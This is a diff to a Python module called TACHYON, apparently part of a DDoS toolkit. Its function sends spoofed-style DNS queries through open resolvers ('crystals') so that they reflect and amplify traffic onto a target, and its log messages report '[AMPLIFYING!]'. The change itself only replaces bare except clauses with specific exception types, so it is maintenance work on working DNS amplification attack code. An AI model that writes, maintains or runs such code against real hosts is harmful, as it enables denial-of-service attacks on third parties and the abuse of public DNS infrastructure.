@@ -49,11 +49,11 @@ def dnsize(ip, port, rounds):
                         try:
                             send(packet, verbose=0) # not using sr1 because non-replies are required
                             print(("[Info] [AI] [TACHYON] Lasered 'crystal' [{}]".format(p_num))+" IS BEING REFLECTED by ["+str(j)+"] using DNS type: "+str(i)+" -> [AMPLIFYING!]")
-                        except:
+                        except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                             print(("[Info] [AI] [TACHYON] Lasered 'crystal' [{}]".format(p_num))+" HAS FAILED to be reflected by ["+str(j)+"] using DNS type: "+str(i)+" -> [PASSING!]")
-            except:
+            except (OSError, socket.error, ssl.SSLError, Scapy_Exception):
                 print("[Error] [AI] [TACHYON] Failed to engage with 'crystal' ["+str(n)+"]")
-    except:
+    except Exception:  # was: bare except
         print("[Error] [AI] [TACHYON] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class TACHYON(object):
@@ -67,7 +67,7 @@ class TACHYON(object):
             port = 443
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except (OSError, socket.error, ssl.SSLError):
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -76,7 +76,7 @@ class TACHYON(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:  # was: bare except
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [TACHYON] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
